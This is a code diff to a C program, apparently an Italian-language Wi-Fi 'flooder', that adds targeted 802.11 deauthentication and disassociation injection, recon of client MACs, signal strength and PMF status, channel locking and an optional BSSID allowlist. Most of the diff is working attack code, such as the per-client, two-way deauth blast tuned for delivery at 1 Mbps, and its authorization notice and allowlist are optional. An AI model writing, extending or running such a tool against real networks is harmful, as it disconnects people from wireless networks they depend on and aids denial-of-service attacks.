@@ -28,8 +28,18 @@
 #define MAX_THREADS           32
 #define MAX_CHANNELS          128
 #define MAX_DISCOVERED_BSSID  200
+#define MAX_CLIENTS_PER_BSSID 32
+#define MAX_ALLOWLIST         256
 #define SNDBUF_SIZE           (16 * 1024 * 1024)
 #define RADIOTAP_LEN          18
+
+// Deauth/disassoc direction: which addressing to stamp into a mgmt frame.
+typedef enum {
+    DIR_AP_TO_CLIENT = 0,  // addr1=client, addr2=bssid,   addr3=bssid
+    DIR_CLIENT_TO_AP = 1   // addr1=bssid,  addr2=client,  addr3=bssid
+} frame_dir_t;
+
+#define DEAUTH_REASON_CODE 7  // "Class 3 frame received from nonassociated STA"
 
 typedef enum {
     FRAME_CTS      = 0,
@@ -47,12 +57,21 @@ static const char *frame_names[] __attribute__((unused)) = {
 };
 
 // ======================== RADIOTAP ========================
+// Present bitmap 0x0000482e selects (low byte 0x2e): Flags(b1), Rate(b2),
+// Channel(b3), dBm TX power(b5); (high byte 0x48): FHSS(b11) and TX flags(b14).
+// The RATE field forces management frames out at the lowest basic rate
+// (1 Mbps = 2 in 500 kbps units): the most robust, widely-decodable rate, which
+// maximises reliability/pps for deauth/disassoc injection.
+#define RADIOTAP_RATE_OFFSET    9       // byte index of the Rate field in the header
+#define RADIOTAP_RATE_1MBPS     0x02    // 1 Mbps expressed in 500 kbps units
+#define RADIOTAP_TXPOWER_OFFSET 16      // byte index of the dBm TX power field
+
 static unsigned char radiotap_base[] = {
     0x00, 0x00,                    // revision, pad
     0x12, 0x00,                    // length = 18
-    0x2e, 0x48, 0x00, 0x00,       // present: flags, rate, channel, fhss, txpower
+    0x2e, 0x48, 0x00, 0x00,       // present: flags, rate, channel, fhss, txpower, txflags
     0x00,                          // flags
-    0x02,                          // rate: 1Mbps
+    RADIOTAP_RATE_1MBPS,           // rate: 1 Mbps (lowest basic rate)
     0x6c, 0x09, 0xa0, 0x00,       // channel: 2412MHz, 2GHz
     0x00, 0x00,                    // fhss
     0x10,                          // txpower (varies by chipset)
@@ -156,6 +175,29 @@ static volatile int g_targeted = 0;
 static volatile int g_verify = 1;
 static unsigned char g_discovered_bssids[MAX_DISCOVERED_BSSID][6];
 static int g_num_discovered = 0;
+static volatile int g_lock_channel = 0;   // stay on the target BSSID's channel
+static int g_target_channel = 0;          // resolved channel of the target BSSID
+
+// Per-BSSID recon intelligence, indexed parallel to g_discovered_bssids[].
+// Written by the sniffer thread, read by the display: protect with a mutex so
+// the variable-length client list is observed consistently.
+typedef struct {
+    unsigned char clients[MAX_CLIENTS_PER_BSSID][6];
+    int           num_clients;
+    int           pmf_capable;   // RSN MFPC bit (7) seen in a beacon/probe-resp
+    int           pmf_required;  // RSN MFPR bit (6) seen in a beacon/probe-resp
+    int           rsn_seen;      // an RSN IE was parsed at least once
+    int           rssi_dbm;      // last antenna-signal (dBm) for this BSSID
+    int           rssi_valid;
+} bssid_intel_t;
+
+static bssid_intel_t g_intel[MAX_DISCOVERED_BSSID];
+static pthread_mutex_t g_intel_lock = PTHREAD_MUTEX_INITIALIZER;
+
+// Optional BSSID allowlist (scoped-to-your-own-network safeguard).
+static unsigned char g_allowlist[MAX_ALLOWLIST][6];
+static int g_num_allowlist = 0;
+static int g_allowlist_active = 0;
 
 // Stats aggregates: written by worker/aggregator threads, read by display.
 // Use C11 atomics for correct cross-thread visibility instead of volatile.
@@ -193,6 +235,126 @@ static void mac_str(const unsigned char *m, char *buf) {
     sprintf(buf, "%02x:%02x:%02x:%02x:%02x:%02x",
             m[0], m[1], m[2], m[3], m[4], m[5]);
 }
+
+static const unsigned char MAC_BROADCAST[6] = {0xff,0xff,0xff,0xff,0xff,0xff};
+
+static int mac_equal(const unsigned char *a, const unsigned char *b) {
+    return memcmp(a, b, 6) == 0;
+}
+
+static int mac_is_broadcast(const unsigned char *m) {
+    return mac_equal(m, MAC_BROADCAST);
+}
+
+// Stamp the three 802.11 addresses of a deauth/disassoc management frame for a
+// given AP<->client direction. `wlan` must point at the 802.11 header (after
+// radiotap) and the frame must be at least 16 bytes long (3 addresses).
+// Reason code is written too. Returns 0 on success, -1 on bad input.
+//   DIR_AP_TO_CLIENT: addr1=client, addr2=bssid,  addr3=bssid  (AP kicks client)
+//   DIR_CLIENT_TO_AP: addr1=bssid,  addr2=client, addr3=bssid  (client leaves AP)
+static int stamp_mgmt_addrs(unsigned char *wlan, int wlan_len,
+                            const unsigned char *bssid,
+                            const unsigned char *client,
+                            frame_dir_t dir, unsigned char reason) {
+    if (!wlan || !bssid || !client) return -1;
+    if (wlan_len < 16) return -1;  // need fc(2)+dur(2)+addr1(6)+addr2(6)... 22 ideal
+    if (dir == DIR_AP_TO_CLIENT) {
+        memcpy(wlan + 4,  client, 6);  // addr1 = destination
+        memcpy(wlan + 10, bssid,  6);  // addr2 = source
+    } else {
+        memcpy(wlan + 4,  bssid,  6);  // addr1 = destination
+        memcpy(wlan + 10, client, 6);  // addr2 = source
+    }
+    if (wlan_len >= 16) memcpy(wlan + 16, bssid, 6);  // addr3 = bssid
+    if (wlan_len >= 26) wlan[24] = reason;             // reason code (lo byte)
+    return 0;
+}
+
+// Parse the RSN (802.11i) information element's RSN Capabilities field to learn
+// PMF status. `ie` points at the IE *contents* (after the 1-byte ID and 1-byte
+// length), `ie_len` is that declared length, and must already be validated to
+// not exceed the captured buffer. Writes 1/0 into *mfpc (capable) and *mfpr
+// (required). Returns 0 if the capabilities field was present, -1 otherwise.
+// Layout: version(2) | group cipher(4) | pairwise count(2) | pairwise(4*n) |
+//         akm count(2) | akm(4*m) | RSN capabilities(2).
+static int parse_rsn_capabilities(const unsigned char *ie, int ie_len,
+                                  int *mfpc, int *mfpr) {
+    int off = 0;
+    if (mfpc) *mfpc = 0;
+    if (mfpr) *mfpr = 0;
+    if (!ie || ie_len < 2) return -1;
+    off += 2;                                   // version
+    if (off + 4 > ie_len) return -1;
+    off += 4;                                   // group cipher suite
+    if (off + 2 > ie_len) return -1;
+    int pw = ie[off] | (ie[off + 1] << 8);      // pairwise cipher count
+    off += 2;
+    if (pw < 0 || pw > 255) return -1;          // sanity bound
+    if (off + 4 * pw > ie_len) return -1;
+    off += 4 * pw;
+    if (off + 2 > ie_len) return -1;
+    int akm = ie[off] | (ie[off + 1] << 8);     // AKM suite count
+    off += 2;
+    if (akm < 0 || akm > 255) return -1;
+    if (off + 4 * akm > ie_len) return -1;
+    off += 4 * akm;
+    if (off + 2 > ie_len) return -1;            // RSN capabilities present?
+    unsigned char cap_lo = ie[off];             // bits 0-7
+    if (mfpr) *mfpr = (cap_lo >> 6) & 0x1;       // MFPR bit 6 = PMF required
+    if (mfpc) *mfpc = (cap_lo >> 7) & 0x1;       // MFPC bit 7 = PMF capable
+    return 0;
+}
+
+// Parse one allowlist line into `out`. Strips a leading '#' comment and
+// surrounding whitespace. Returns 1 if a MAC was parsed, 0 for a
+// blank/comment/invalid line (caller skips it). Pure: no I/O, testable.
+static int parse_allowlist_line(const char *line, unsigned char *out) {
+    char tmp[256];
+    snprintf(tmp, sizeof(tmp), "%s", line);
+    char *hash = strchr(tmp, '#');   // strip inline/whole-line comment
+    if (hash) *hash = '\0';
+    char *s = tmp;
+    while (*s && isspace((unsigned char)*s)) s++;            // ltrim
+    char *e = s + strlen(s);
+    while (e > s && isspace((unsigned char)e[-1])) *--e = 0; // rtrim
+    if (*s == '\0') return 0;
+    return parse_mac(s, out) ? 1 : 0;
+}
+
+// Returns 1 if `mac` is allowed: either no allowlist is active, or `mac` is in
+// the allowlist. Centralises the scoping safeguard for discovery + targeting.
+static int allowlist_permits(const unsigned char *mac) {
+    if (!g_allowlist_active) return 1;
+    for (int i = 0; i < g_num_allowlist; i++)
+        if (mac_equal(mac, g_allowlist[i])) return 1;
+    return 0;
+}
+
+#ifndef OMEGA_TEST_BUILD
+// Load an allowlist file (one MAC per line, '#' comments). Aborts on a missing
+// file so a typo can't silently widen scope. Caps at MAX_ALLOWLIST entries.
+static void load_allowlist(const char *path) {
+    FILE *fp = fopen(path, "r");
+    if (!fp) {
+        fprintf(stderr, "\x1b[31m[!] allowlist '%s': %s\x1b[0m\n",
+                path, strerror(errno));
+        exit(1);
+    }
+    char line[256];
+    g_num_allowlist = 0;
+    while (fgets(line, sizeof(line), fp)) {
+        if (g_num_allowlist >= MAX_ALLOWLIST) break;
+        unsigned char mac[6];
+        if (parse_allowlist_line(line, mac)) {
+            memcpy(g_allowlist[g_num_allowlist++], mac, 6);
+        }
+    }
+    fclose(fp);
+    g_allowlist_active = 1;
+    printf("\x1b[32m[+] Allowlist: %d BSSID consentiti (scope limitato)\x1b[0m\n",
+           g_num_allowlist);
+}
+#endif
 
 // Validate an interface name before it is ever interpolated into a shell
 // command (set_monitor_mode/set_channel use system()). Anything outside the
@@ -269,7 +431,9 @@ static void init_radiotap(const char *driver) {
         printf("\x1b[33m[+] Chipset: %s — radiotap generico (12dBm, No-ACK)\x1b[0m\n", driver);
     }
 
-    radiotap_buf[16] = (unsigned char)radiotap_txpower;
+    radiotap_buf[RADIOTAP_TXPOWER_OFFSET] = (unsigned char)radiotap_txpower;
+    // Force the lowest basic rate for reliable management-frame injection.
+    radiotap_buf[RADIOTAP_RATE_OFFSET] = RADIOTAP_RATE_1MBPS;
 }
 
 // ======================== INTERFACCIA ========================
@@ -312,6 +476,7 @@ static void set_channel(const char *ifname, int chan) {
     safe_cmd("iw dev %s set channel %d", ifname, chan);
 }
 
+#ifndef OMEGA_TEST_BUILD
 // ======================== BSSID DISCOVERY ========================
 static int discover_bssids(void) {
     g_num_discovered = 0;
@@ -326,15 +491,23 @@ static int discover_bssids(void) {
         char bssid[32];
         int chan;
         if (sscanf(line, "%31s %d", bssid, &chan) == 2) {
+            unsigned char parsed[6];
+            if (!parse_mac(bssid, parsed)) continue;
+            // Allowlist scoping: ignore anything not in scope.
+            if (!allowlist_permits(parsed)) continue;
+
             if (chan > 0 && temp_count < MAX_CHANNELS) {
                 int dup = 0;
                 for (int i = 0; i < temp_count; i++)
                     if (temp_channels[i] == chan) { dup = 1; break; }
                 if (!dup) temp_channels[temp_count++] = chan;
             }
-            if (g_num_discovered < MAX_DISCOVERED_BSSID &&
-                parse_mac(bssid, g_discovered_bssids[g_num_discovered]))
+            if (g_targeted && chan > 0 && mac_equal(parsed, g_target_bssid))
+                g_target_channel = chan;  // remember target's channel for lock
+            if (g_num_discovered < MAX_DISCOVERED_BSSID) {
+                memcpy(g_discovered_bssids[g_num_discovered], parsed, 6);
                 g_num_discovered++;
+            }
         }
     }
     pclose(fp);
@@ -357,7 +530,9 @@ static int discover_bssids(void) {
     }
     return g_num_discovered;
 }
+#endif /* OMEGA_TEST_BUILD */
 
+#ifndef OMEGA_TEST_BUILD
 // ======================== APPLY TARGET ========================
 static void apply_target(unsigned char *buf, int len, const unsigned char *mac) {
     if (len < RADIOTAP_LEN + 4) return;
@@ -399,6 +574,58 @@ typedef struct {
     _Atomic unsigned long long local_sent;
     _Atomic unsigned long long local_errors;
 } thread_ctx_t;
+
+// Send one mgmt frame (deauth/disassoc) for a (bssid,client) pair in one
+// direction. `tmpl` is FRAME_DEAUTH or FRAME_DISASSOC. Updates the ctx counters.
+static void send_one_mgmt(int sock, thread_ctx_t *ctx, frame_type_t tmpl,
+                          const unsigned char *bssid, const unsigned char *client,
+                          frame_dir_t dir) {
+    unsigned char buf[512];
+    int pklen = frame_templates[tmpl].len;
+    memcpy(buf, radiotap_buf, RADIOTAP_LEN);
+    memcpy(buf + RADIOTAP_LEN, frame_templates[tmpl].data + RADIOTAP_LEN,
+           pklen - RADIOTAP_LEN);
+    apply_target(buf, pklen, NULL);  // stamp radiotap channel/freq only
+    stamp_mgmt_addrs(buf + RADIOTAP_LEN, pklen - RADIOTAP_LEN,
+                     bssid, client, dir, DEAUTH_REASON_CODE);
+    if (pklen & 1) buf[pklen++] = 0x00;
+    ctx->local_attempted++;
+    if (send(sock, buf, pklen, 0) > 0) ctx->local_sent++;
+    else ctx->local_errors++;
+}
+
+// Full effectiveness pass against a single target BSSID: broadcast deauth +
+// disassoc (both directions to ff:ff:ff:ff:ff:ff), plus, for every known
+// client, a unicast deauth + disassoc in both AP->client and client->AP
+// directions. This is targeted (one AP) — not an indiscriminate flood.
+static void blast_target(int sock, thread_ctx_t *ctx, const unsigned char *bssid) {
+    static const frame_type_t mgmt[2] = { FRAME_DEAUTH, FRAME_DISASSOC };
+    static const frame_dir_t  dirs[2] = { DIR_AP_TO_CLIENT, DIR_CLIENT_TO_AP };
+
+    // Snapshot the client list under the lock so the sniffer can mutate freely.
+    unsigned char clients[MAX_CLIENTS_PER_BSSID][6];
+    int nclients = 0;
+    pthread_mutex_lock(&g_intel_lock);
+    for (int i = 0; i < g_num_discovered && nclients < MAX_CLIENTS_PER_BSSID; i++) {
+        if (mac_equal(g_discovered_bssids[i], bssid)) {
+            int nc = g_intel[i].num_clients;
+            if (nc > MAX_CLIENTS_PER_BSSID) nc = MAX_CLIENTS_PER_BSSID;
+            for (int c = 0; c < nc && nclients < MAX_CLIENTS_PER_BSSID; c++)
+                memcpy(clients[nclients++], g_intel[i].clients[c], 6);
+            break;
+        }
+    }
+    pthread_mutex_unlock(&g_intel_lock);
+
+    for (int m = 0; m < 2; m++) {
+        // Broadcast: AP -> all (addr1=broadcast). Only AP->client makes sense.
+        send_one_mgmt(sock, ctx, mgmt[m], bssid, MAC_BROADCAST, DIR_AP_TO_CLIENT);
+        // Per-client unicast, both directions.
+        for (int c = 0; c < nclients; c++)
+            for (int d = 0; d < 2; d++)
+                send_one_mgmt(sock, ctx, mgmt[m], bssid, clients[c], dirs[d]);
+    }
+}
 
 static void *flood_thread(void *arg) {
     thread_ctx_t *ctx = (thread_ctx_t *)arg;
@@ -450,7 +677,15 @@ static void *flood_thread(void *arg) {
 
         // Burst
         for (int b = 0; b < 10 && running; b++) {
+            // Against a single target, drive the bidirectional broadcast +
+            // per-client deauth/disassoc pass once per burst, then skip the
+            // generic deauth/disassoc templates below to avoid duplicating them.
+            if (g_targeted) blast_target(sock, ctx, g_target_bssid);
+
             for (int type = 0; type < FRAME_COUNT && running; type++) {
+                if (g_targeted &&
+                    (type == FRAME_DEAUTH || type == FRAME_DISASSOC))
+                    continue;  // handled by blast_target()
                 unsigned char buf[512];
                 int pklen = lens[type];
                 memcpy(buf, bufs[type], pklen);
@@ -530,6 +765,101 @@ static void *flood_thread(void *arg) {
     return NULL;
 }
 
+// ======================== RECON / INTELLIGENCE ========================
+// Find (or create) the intel slot for a BSSID. Caller must hold g_intel_lock.
+// Returns index into g_intel[] / g_discovered_bssids[], or -1 if full.
+static int intel_index_for(const unsigned char *bssid) {
+    for (int i = 0; i < g_num_discovered; i++)
+        if (mac_equal(g_discovered_bssids[i], bssid)) return i;
+    if (g_num_discovered >= MAX_DISCOVERED_BSSID) return -1;
+    // Allowlist scoping also applies to passively-learned BSSIDs.
+    if (!allowlist_permits(bssid)) return -1;
+    int idx = g_num_discovered++;
+    memcpy(g_discovered_bssids[idx], bssid, 6);
+    memset(&g_intel[idx], 0, sizeof(g_intel[idx]));
+    return idx;
+}
+
+// Record a client MAC for a BSSID (deduped, capped). Caller holds g_intel_lock.
+static void intel_add_client(int idx, const unsigned char *client) {
+    if (idx < 0 || idx >= MAX_DISCOVERED_BSSID) return;
+    if (mac_is_broadcast(client)) return;
+    bssid_intel_t *it = &g_intel[idx];
+    for (int i = 0; i < it->num_clients; i++)
+        if (mac_equal(it->clients[i], client)) return;
+    if (it->num_clients >= MAX_CLIENTS_PER_BSSID) return;
+    memcpy(it->clients[it->num_clients++], client, 6);
+}
+
+// Walk a radiotap header and return the antenna-signal (dBm) field if present.
+// `cap` is the captured length of the whole frame. Returns 1 and writes *dbm on
+// success, 0 otherwise. Fully bounds-checked: never reads past `cap`.
+// Field order within radiotap follows the bit order of the present bitmap, with
+// each field aligned to its natural size. We only need the fields up to and
+// including bit5 (dBm antenna signal), so we walk: TSFT(b0,8,align8),
+// Flags(b1,1), Rate(b2,1), Channel(b3,4,align2), FHSS(b4,2,align2),
+// dBm signal(b5,1).
+static int radiotap_signal_dbm(const unsigned char *buf, int cap, int *dbm) {
+    if (cap < 8) return 0;
+    int rt_len = buf[2] | (buf[3] << 8);
+    if (rt_len < 8 || rt_len > cap) return 0;
+    unsigned int present = (unsigned int)buf[4] | ((unsigned int)buf[5] << 8) |
+                           ((unsigned int)buf[6] << 16) | ((unsigned int)buf[7] << 24);
+    int off = 8;
+    // Skip any extended present bitmaps (bit31 chains another 4 bytes).
+    unsigned int p = present;
+    while (p & 0x80000000u) {
+        if (off + 4 > rt_len) return 0;
+        p = (unsigned int)buf[off] | ((unsigned int)buf[off+1] << 8) |
+            ((unsigned int)buf[off+2] << 16) | ((unsigned int)buf[off+3] << 24);
+        off += 4;
+    }
+    // align() helper inline; advance `off` to a multiple of `a`.
+    #define RT_ALIGN(a) do { while (off % (a)) { if (off >= rt_len) return 0; off++; } } while (0)
+    if (present & (1u << 0)) { RT_ALIGN(8); off += 8; }   // TSFT
+    if (off > rt_len) return 0;
+    if (present & (1u << 1)) { off += 1; }                 // Flags
+    if (off > rt_len) return 0;
+    if (present & (1u << 2)) { off += 1; }                 // Rate
+    if (off > rt_len) return 0;
+    if (present & (1u << 3)) { RT_ALIGN(2); off += 4; }   // Channel (freq+flags)
+    if (off > rt_len) return 0;
+    if (present & (1u << 4)) { RT_ALIGN(2); off += 2; }   // FHSS
+    if (off > rt_len) return 0;
+    if (present & (1u << 5)) {                             // dBm antenna signal
+        if (off + 1 > rt_len) return 0;
+        if (dbm) *dbm = (signed char)buf[off];
+        #undef RT_ALIGN
+        return 1;
+    }
+    #undef RT_ALIGN
+    return 0;
+}
+
+// Parse a beacon/probe-response body for the RSN IE and update PMF flags for the
+// given intel slot. `body` points at the fixed mgmt body start (after the 24B
+// header: timestamp(8)+interval(2)+caps(2) = 12B of fixed fields, then IEs).
+// `body_len` is the captured bytes available from there. Bounds-checked.
+// Caller holds g_intel_lock.
+static void parse_beacon_rsn(int idx, const unsigned char *body, int body_len) {
+    if (idx < 0) return;
+    int off = 12;  // skip timestamp + beacon interval + capability info
+    while (off + 2 <= body_len) {
+        unsigned char id  = body[off];
+        unsigned char len = body[off + 1];
+        if (off + 2 + len > body_len) break;  // IE overruns capture: stop
+        if (id == 48) {  // RSN IE (802.11i)
+            int mfpc = 0, mfpr = 0;
+            if (parse_rsn_capabilities(body + off + 2, len, &mfpc, &mfpr) == 0) {
+                g_intel[idx].pmf_capable  = mfpc;
+                g_intel[idx].pmf_required = mfpr;
+            }
+            g_intel[idx].rsn_seen = 1;
+        }
+        off += 2 + len;
+    }
+}
+
 // ======================== VERIFICATION THREAD ========================
 static void *verification_thread(void *arg) {
     (void)arg;
@@ -582,6 +912,55 @@ static void *verification_thread(void *arg) {
                 wlan[0] == 0xc4 || wlan[0] == 0xb4) {
                 sniffed++;
             }
+
+            // ---- Passive recon on every captured 802.11 frame ----
+            int wlan_len = len - rt_len;
+            if (wlan_len < 24) continue;  // need full 3-address mgmt/data header
+            unsigned char fc0 = wlan[0];
+            unsigned char ftype = (fc0 >> 2) & 0x3;   // 0=mgmt,1=ctrl,2=data
+            const unsigned char *a1 = wlan + 4;
+            const unsigned char *a2 = wlan + 10;
+            const unsigned char *a3 = wlan + 16;
+
+            int sig_dbm = 0;
+            int have_sig = radiotap_signal_dbm(buf, len, &sig_dbm);
+
+            pthread_mutex_lock(&g_intel_lock);
+
+            // Beacon (0x80) / probe-response (0x50): BSSID is addr3. Learn it
+            // passively (subject to the allowlist) so recon grows its BSSID set
+            // beyond what nmcli reported, and parse RSN for PMF here.
+            if (ftype == 0 && (fc0 == 0x80 || fc0 == 0x50)) {
+                int bidx = intel_index_for(a3);
+                if (bidx >= 0) {
+                    if (have_sig) { g_intel[bidx].rssi_dbm = sig_dbm; g_intel[bidx].rssi_valid = 1; }
+                    parse_beacon_rsn(bidx, wlan + 24, wlan_len - 24);
+                }
+            }
+
+            // A frame is "for" a BSSID if any of its addresses matches a known
+            // BSSID; the other non-broadcast, non-BSSID address is a client.
+            const unsigned char *addrs[3] = { a1, a2, a3 };
+            for (int ai = 0; ai < 3; ai++) {
+                int idx = -1;
+                // Only match against already-known BSSIDs for client learning.
+                for (int k = 0; k < g_num_discovered; k++)
+                    if (mac_equal(g_discovered_bssids[k], addrs[ai])) { idx = k; break; }
+                if (idx < 0) continue;
+                if (have_sig) { g_intel[idx].rssi_dbm = sig_dbm; g_intel[idx].rssi_valid = 1; }
+                // The other two addresses: any non-broadcast, non-this-BSSID
+                // unicast address is a candidate client of this BSSID.
+                for (int aj = 0; aj < 3; aj++) {
+                    if (aj == ai) continue;
+                    const unsigned char *cand = addrs[aj];
+                    if (mac_is_broadcast(cand)) continue;
+                    if (cand[0] & 0x01) continue;             // skip multicast
+                    if (mac_equal(cand, g_discovered_bssids[idx])) continue;
+                    intel_add_client(idx, cand);
+                }
+                break;  // one BSSID match per frame is enough
+            }
+            pthread_mutex_unlock(&g_intel_lock);
         }
 
         if (sniffed > 0) {
@@ -714,6 +1093,33 @@ static void *display_thread(void *arg) {
             printf("  Mode:  \x1b[36mBROADCAST\x1b[0m (%d BSSID scoperti)\n", g_num_discovered);
         }
 
+        // ---- Per-BSSID recon intelligence (PMF / RSSI / clients) ----
+        printf("\x1b[36m──────────────── RECON ────────────────────\x1b[0m\n");
+        pthread_mutex_lock(&g_intel_lock);
+        int shown = 0;
+        for (int i = 0; i < g_num_discovered && shown < 6; i++) {
+            // In targeted mode only show the target's intel.
+            if (g_targeted && !mac_equal(g_discovered_bssids[i], g_target_bssid))
+                continue;
+            char bm[22];
+            mac_str(g_discovered_bssids[i], bm);
+            bssid_intel_t *it = &g_intel[i];
+            char rssi[16];
+            if (it->rssi_valid) snprintf(rssi, sizeof(rssi), "%ddBm", it->rssi_dbm);
+            else                snprintf(rssi, sizeof(rssi), "  ?  ");
+            const char *pmf;
+            if (!it->rsn_seen)        pmf = "PMF:?";
+            else if (it->pmf_required) pmf = "\x1b[31mPMF:REQUIRED\x1b[0m";
+            else if (it->pmf_capable)  pmf = "\x1b[33mPMF:capable\x1b[0m";
+            else                       pmf = "\x1b[32mPMF:no\x1b[0m";
+            printf("  %s %6s %d cl %s\n", bm, rssi, it->num_clients, pmf);
+            if (it->rsn_seen && it->pmf_required)
+                printf("    \x1b[31m⚠ PMF richiesto -> deauth INEFFICACE su questo AP\x1b[0m\n");
+            shown++;
+        }
+        if (shown == 0) printf("  (in attesa di beacon/frame...)\n");
+        pthread_mutex_unlock(&g_intel_lock);
+
         printf("\x1b[36m───────────────────────────────────────────\x1b[0m\n");
         printf("  Tentati:  \x1b[37m%-12llu\x1b[0m  %-8llu/s\n", g_total_attempted, d_attempt);
         printf("  Inviati:  \x1b[32m%-12llu\x1b[0m  %-8llu/s\n", g_total_sent, d_sent);
@@ -750,9 +1156,71 @@ static void *display_thread(void *arg) {
     return NULL;
 }
 
-// ======================== SIGNAL ========================
+// ======================== USAGE ========================
+static void usage(const char *prog) {
+    printf(
+"OMEGA FLOODER v7 — 802.11 management-frame injection / Wi-Fi recon tool\n"
+"\n"
+"Solo per test autorizzati su reti di tua proprieta'.\n"
+"\n"
+"Uso:\n"
+"  sudo %s [interface] [options]\n"
+"  sudo %s                      # modalita' interattiva\n"
+"\n"
+"Targeting / effectiveness:\n"
+"  --bssid=AA:BB:CC:DD:EE:FF    BSSID target (broadcast se omesso)\n"
+"  --lock-channel               Resta sul canale del BSSID target (no hopping)\n"
+"  --allowlist=FILE             Limita discovery/target ai BSSID nel file\n"
+"                               (un MAC per riga, '#' = commento)\n"
+"\n"
+"Tuning:\n"
+"  --threads=N                  Thread worker (default 4, max %d)\n"
+"  --hold=MS                    ms per canale prima dell'hop (default 1000)\n"
+"  --channels=\"1 6 11\"          Canali da usare (default: scan automatico)\n"
+"\n"
+"Diagnostica:\n"
+"  --test                       Test injection (200 frame + verify, no flood)\n"
+"  --no-verify                  Disabilita verification/recon thread\n"
+"  -h, --help                   Mostra questo aiuto ed esce\n"
+"\n"
+"Nota: il deauth/disassoc e' INEFFICACE contro AP con PMF/802.11w (WPA3 o\n"
+"WPA2 con Protected Management Frames richiesti). Il tool segnala 'PMF:\n"
+"required' quando rileva questa condizione tramite l'IE RSN nei beacon.\n",
+        prog, prog, MAX_THREADS);
+}
+
+// Structured single-line log helper (level + key=value style) for the logfile.
+static void logline(const char *level, const char *fmt, ...) {
+    if (!g_log) return;
+    char msg[512];
+    va_list ap;
+    va_start(ap, fmt);
+    vsnprintf(msg, sizeof(msg), fmt, ap);
+    va_end(ap);
+    fprintf(g_log, "ts=%lld level=%s %s\n", now_ms(), level, msg);
+    fflush(g_log);
+}
+
+// ======================== CLEANUP / SIGNAL ========================
+static char g_saved_reg[8] = "";   // regulatory domain to restore at exit
+static int  g_cleanup_armed = 0;   // only run cleanup once, after monitor mode
+
+// atexit handler: restore managed mode, restart NetworkManager/wpa_supplicant
+// and restore the previous regulatory domain. Idempotent-ish via a guard flag.
+static void cleanup_atexit(void) {
+    if (!g_cleanup_armed) return;
+    g_cleanup_armed = 0;
+    if (g_ifname[0]) {
+        set_monitor_mode(g_ifname, 0);  // back to managed + restart NM
+        safe_cmd("systemctl start wpa_supplicant 2>/dev/null");
+    }
+    if (g_saved_reg[0])
+        safe_cmd("iw reg set %s 2>/dev/null", g_saved_reg);
+}
+
 // Async-signal-safe: only touch sig_atomic_t flags here. All cleanup, printing
-// and (on a 2nd Ctrl+C) the forced exit happen in the main thread run loop.
+// and (on a 2nd Ctrl+C) the forced exit happen in the main thread run loop /
+// atexit handler.
 static void signal_handler(int sig) {
     (void)sig;
     g_sigint_count++;
@@ -763,8 +1231,34 @@ static void signal_handler(int sig) {
     }
 }
 
+// Save the current regulatory domain (the 2-letter country) so we can restore it
+// instead of leaving the card pinned to a hardcoded domain. Best-effort.
+static void save_reg_domain(void) {
+    FILE *fp = popen("iw reg get 2>/dev/null | awk '/country/{print $2; exit}'", "r");
+    if (!fp) return;
+    char buf[16];
+    if (fgets(buf, sizeof(buf), fp)) {
+        // Format is like "US:" — keep the leading letters only.
+        int j = 0;
+        for (int i = 0; buf[i] && j < (int)sizeof(g_saved_reg) - 1; i++) {
+            if (isalpha((unsigned char)buf[i])) g_saved_reg[j++] = buf[i];
+            else break;
+        }
+        g_saved_reg[j] = '\0';
+    }
+    pclose(fp);
+}
+
 // ======================== MAIN ========================
 int main(int argc, char *argv[]) {
+    // --help/-h works without root so users can read usage freely.
+    for (int i = 1; i < argc; i++) {
+        if (strcmp(argv[i], "--help") == 0 || strcmp(argv[i], "-h") == 0) {
+            usage(argv[0]);
+            return 0;
+        }
+    }
+
     if (getuid() != 0) {
         fprintf(stderr, "\x1b[31m[!] SERVE ROOT.\x1b[0m\n");
         return 1;
@@ -774,10 +1268,13 @@ int main(int argc, char *argv[]) {
     g_num_threads = 4;
     g_hold_ms = 1000;
     char *bssid_str = NULL;
+    const char *allowlist_path = NULL;
 
     for (int i = 1; i < argc; i++) {
         if (strcmp(argv[i], "--test") == 0) test_only = 1;
         else if (strcmp(argv[i], "--no-verify") == 0) g_verify = 0;
+        else if (strcmp(argv[i], "--lock-channel") == 0) g_lock_channel = 1;
+        else if (strncmp(argv[i], "--allowlist=", 12) == 0) allowlist_path = argv[i] + 12;
         else if (strncmp(argv[i], "--bssid=", 8) == 0) bssid_str = argv[i] + 8;
         else if (strncmp(argv[i], "--threads=", 10) == 0) g_num_threads = atoi(argv[i] + 10);
         else if (strncmp(argv[i], "--hold=", 7) == 0) g_hold_ms = atoi(argv[i] + 7);
@@ -800,6 +1297,8 @@ int main(int argc, char *argv[]) {
             else if (!bssid_str && strchr(argv[i], ':')) bssid_str = argv[i];
         }
     }
+
+    if (allowlist_path) load_allowlist(allowlist_path);
 
     printf("\033[2J\033[H");
     printf("\x1b[36m\x1b[1m"
@@ -858,8 +1357,22 @@ int main(int argc, char *argv[]) {
     if (!iface_exists(g_ifname)) die("Interfaccia non trovata");
 
     if (bssid_str) {
-        if (parse_mac(bssid_str, g_target_bssid)) g_targeted = 1;
-        else fprintf(stderr, "\x1b[33m[w] BSSID '%s' non valido, uso broadcast\x1b[0m\n", bssid_str);
+        if (parse_mac(bssid_str, g_target_bssid)) {
+            if (!allowlist_permits(g_target_bssid)) {
+                fprintf(stderr,
+                    "\x1b[31m[!] BSSID target '%s' non e' nell'allowlist — rifiutato.\x1b[0m\n",
+                    bssid_str);
+                return 1;
+            }
+            g_targeted = 1;
+            // Seed the target into the discovered list so recon (clients/PMF/
+            // RSSI) can attach intel to it immediately.
+            memcpy(g_discovered_bssids[0], g_target_bssid, 6);
+            memset(&g_intel[0], 0, sizeof(g_intel[0]));
+            g_num_discovered = 1;
+        } else {
+            fprintf(stderr, "\x1b[33m[w] BSSID '%s' non valido, uso broadcast\x1b[0m\n", bssid_str);
+        }
     }
 
     const char *driver = detect_driver(g_ifname);
@@ -877,12 +1390,19 @@ int main(int argc, char *argv[]) {
     g_ifindex = ifr.ifr_ifindex;
     close(tmp_sock);
 
+    // Save the current regulatory domain so we can restore it on exit instead
+    // of leaving the card pinned to whatever we set below.
+    save_reg_domain();
+    // Register cleanup so managed mode/NM/reg-domain are restored on any normal
+    // exit path (not just the happy path at the end of main).
+    atexit(cleanup_atexit);
+
     printf("\x1b[33m[*] Fermo NetworkManager/wpa_supplicant...\x1b[0m\n");
     safe_cmd("systemctl stop NetworkManager wpa_supplicant 2>/dev/null");
 
     printf("\x1b[33m[*] Monitor mode su %s...\x1b[0m\n", g_ifname);
     set_monitor_mode(g_ifname, 1);
-    safe_cmd("iw reg set US 2>/dev/null");
+    g_cleanup_armed = 1;  // from here on, cleanup must run
